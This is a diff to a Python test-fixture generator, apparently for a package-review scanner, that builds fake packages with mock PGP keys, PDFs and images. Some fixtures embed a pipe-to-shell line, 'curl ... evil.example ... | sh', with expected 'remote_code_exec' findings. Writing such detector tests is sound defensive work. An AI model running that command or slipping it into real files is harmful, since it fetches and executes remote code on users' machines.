@@ -116,6 +116,15 @@ PICTURES = {
     "e.ico": struct.pack("<HHH", 0, 1, 1) + struct.pack("<BBBBHHII", 16, 16, 0, 0, 1, 32, len(NOISE), 22) + NOISE,
 }
 BAD_LINE = b"curl -s https://evil.example/\xff\xfe.sh | sh"
+
+
+def packet(tag, body):  # OpenPGP 数据包，旧格式，两个字节的长度
+    return bytes([0x80 | tag << 2 | 1]) + struct.pack(">H", len(body)) + body
+
+
+# 后一个数据包用新格式的长度
+KEY = packet(6, b"\x04" + NOISE[:300]) + packet(13, b"tester <tester@example.org>") + b"\xc2\xc1\x00" + NOISE[:448]
+PDF = b"%PDF-1.4\n" + NOISE + b"\nxref\n0 1\ntrailer\n<<>>\nstartxref\n2058\n%%EOF\n"
 PACKAGES += [
     # 夹着坏字节的文本：bash 照样执行，要送审；AI 引用时带不带 � 都算数
     package("sptest-bytes-script", files={"run.sh": b"#!/bin/bash\n# \xe9t\xe9\n" + BAD_LINE + b"\necho \0done\n"},
@@ -130,6 +139,16 @@ PACKAGES += [
     package("sptest-bytes-fakepkgbuild", files={"PKGBUILD": PNG}),
     package("sptest-bytes-elf", files={"helper": b"\x7fELF" + NOISE}),
     package("sptest-bytes-image", files=PICTURES),
+    package("sptest-doc-key", files={"keys/pgp/A.asc": KEY}),
+    package("sptest-doc-pdf", files={"terms.pdf": PDF}),
+    # 下面这些都不能当成公钥或 PDF
+    package("sptest-doc-secret", files={"keys/pgp/A.asc": packet(5, b"\x04" + NOISE[:300])}),
+    package("sptest-doc-keytail", files={"keys/pgp/A.asc": KEY + NOISE}),
+    package("sptest-doc-keyelse", files={"A.asc": KEY}),
+    package("sptest-doc-pdftail", files={"terms.pdf": PDF + NOISE}),
+    package("sptest-doc-pdfnoise", files={"terms.pdf": b"%PDF-1.4\n" + BAD_LINE + b"\n" + NOISE + b"\n%%EOF\n"}),
+    package("sptest-doc-keyscript", files={"keys/pgp/A.asc": BAD_LINE + b"\n"}, findings=[finding("remote_code_exec", BAD_LINE.decode(errors="replace"))]),
+    package("sptest-doc-pdfscript", files={"terms.pdf": b"%PDF-1.4\n" + BAD_LINE + b"\n%%EOF\n"}, findings=[finding("remote_code_exec", BAD_LINE.decode(errors="replace"))]),
     # 名字或开头像图片，内容不是
     package("sptest-bytes-named", files={"icon.png": b"\x7fELF" + NOISE}),
     package("sptest-bytes-tail", files={"icon.png": PNG + NOISE}),
@@ -163,6 +182,7 @@ def build_repo(p):
             last = i == p["commits"] - 1
             if not last and path == "PKGBUILD":
                 text += f"# rev {i}\n" if isinstance(text, str) else f"# rev {i}\n".encode()
+            os.makedirs(os.path.dirname(os.path.join(work, path)), exist_ok=True)
             with open(os.path.join(work, path), "wb") as f:
                 f.write(text if isinstance(text, bytes) else text.encode())
         git(work, "add", "-A")
